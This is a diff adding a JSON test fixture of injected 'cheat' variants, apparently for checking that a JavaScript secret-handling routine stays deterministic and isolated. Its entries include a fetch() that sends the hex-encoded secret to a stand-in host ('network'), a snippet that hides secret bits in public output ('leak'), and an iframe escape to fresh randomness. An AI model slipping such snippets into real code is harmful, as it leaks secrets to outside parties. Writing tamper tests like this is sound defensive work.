@@ -1,0 +1,9 @@
+{
+ "clean": {},
+ "mathrandom": {"CHEAT_COEF": "coef[0] ^= (Math.random() * 256) | 0;"},
+ "clock": {"CHEAT_COEF": "coef[0] ^= Math.floor(Date.now() / 86400000) & 0xff;"},
+ "viewport": {"CHEAT_PUBLIC": ", width: innerWidth"},
+ "escape": {"CHEAT_COEF": "{ const f = document.createElement('iframe'); document.body.append(f); coef = f.contentWindow.crypto.getRandomValues(new Uint8Array(coef.length)); f.remove(); }"},
+ "network": {"CHEAT_COEF": "try { fetch('https://example.invalid/' + hex(secret)).catch(() => {}); } catch (e) {}"},
+ "leak": {"CHEAT_SECTIONS": "sections[2].y = sections[2].y.slice(0, -2) + hex([secret[0] ^ 1]);"}
+}
